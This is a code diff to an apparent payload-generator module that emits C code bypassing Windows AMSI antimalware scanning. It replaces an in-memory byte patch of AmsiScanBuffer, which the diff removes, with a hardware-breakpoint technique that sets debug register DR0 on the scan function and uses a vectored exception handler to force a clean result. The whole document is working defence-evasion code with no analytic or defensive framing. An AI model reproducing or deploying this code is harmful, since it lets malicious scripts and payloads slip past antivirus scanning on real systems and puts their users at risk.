@@ -1,13 +1,58 @@
 class _amsi_bypass:
     def __init__(self):
         self.name = "amsi-bypass"
-        self.desc = "AMSI Bypass patches AmsiScanBuffer to return E_INVALIDARG"
+        self.desc = "AMSI Bypass via HWBP + VEH monitoring DR0"
 
     def gen_header(self):
         return "int _patch_amsi(void);"
 
     def gen_helpers(self):
         return """
+static void* _veh_handle = 0;
+static void* _amsi_scan_addr = 0;
+
+static long _veh_handler(struct _EXCEPTION_POINTERS* exc_info) {
+    if (!exc_info) return EXCEPTION_CONTINUE_SEARCH;
+
+    if (exc_info->ExceptionRecord->ExceptionCode != EXCEPTION_SINGLE_STEP)
+        return EXCEPTION_CONTINUE_SEARCH;
+
+    #if defined(_WIN64)
+    if (exc_info->ContextRecord->Rip != (unsigned long long)_amsi_scan_addr)
+        return EXCEPTION_CONTINUE_SEARCH;
+    exc_info->ContextRecord->Rax = 0;
+    #else
+    if (exc_info->ContextRecord->Eip != (unsigned long)_amsi_scan_addr)
+        return EXCEPTION_CONTINUE_SEARCH;
+    exc_info->ContextRecord->Eax = 0;
+    #endif
+
+    return EXCEPTION_CONTINUE_EXECUTION;
+}
+
+typedef long (NTAPI *fn_veh)(long, void*);
+
+static int _set_dr0(void* addr) {
+    CONTEXT ctx = {0};
+    ctx.ContextFlags = CONTEXT_DEBUG_REGISTERS;
+
+    if (!GetThreadContext(GetCurrentThread(), &ctx))
+        return 0;
+
+    #if defined(_WIN64)
+    ctx.Dr0 = (unsigned long long)addr;
+    #else
+    ctx.Dr0 = (unsigned long)addr;
+    #endif
+
+    ctx.Dr7 = (ctx.Dr7 & ~0xF) | 0x1;
+
+    if (!SetThreadContext(GetCurrentThread(), &ctx))
+        return 0;
+
+    return 1;
+}
+
 static void* _get_amsi_module(void) {
     void* h = GetModuleHandleA("amsi.dll");
     if (!h) {
@@ -18,36 +63,27 @@ static void* _get_amsi_module(void) {
 }
 """
 
-    def gen_code(self, hash_target):
-        return f"""
-int _patch_amsi(void) {{
+    def gen_code(self, hash_target=None):
+        return """
+int _patch_amsi(void) {
     void* amsi_base = _get_amsi_module();
-    if (!amsi_base) return 1;
+    if (!amsi_base) return 0;
 
-    void* target = _resolve_export(amsi_base, 0x{hash_target:08X}U);
+    void* target = _resolve_export(amsi_base, 0x29FCD18EU);
     if (!target) return 0;
 
-    unsigned long old_protect = 0;
-    if (!VirtualProtect(target, 16, PAGE_EXECUTE_READWRITE, &old_protect))
-        return 0;
+    _amsi_scan_addr = target;
 
-    unsigned char* patch_ptr = (unsigned char*)target;
-    patch_ptr[0] = 0xB8u;
-    *(unsigned int*)(patch_ptr + 1) = 0x80070057u;
-    patch_ptr[5] = 0xC3u;
+    fn_veh add_veh = (fn_veh)GetProcAddress(GetModuleHandleA("kernel32.dll"), "AddVectoredExceptionHandler");
+    if (!add_veh) return 0;
 
-    unsigned long tmp_protect = 0;
-    VirtualProtect(target, 16, old_protect, &tmp_protect);
+    _veh_handle = add_veh(1, (void*)_veh_handler);
+    if (!_veh_handle) return 0;
 
-    void* ntdll = _get_ntdll_base();
-    if (ntdll) {{
-        typedef int (NTAPI *fn_flush)(void*, void*, unsigned long);
-        fn_flush flush_fn = (fn_flush)_resolve_export(ntdll, 0x{self._hash('NtFlushInstructionCache'):08X}U);
-        if (flush_fn) flush_fn((void*)-1, target, 16);
-    }}
+    if (!_set_dr0(target)) return 0;
 
     return 1;
-}}
+}
 """
 
     def _hash(self, name):
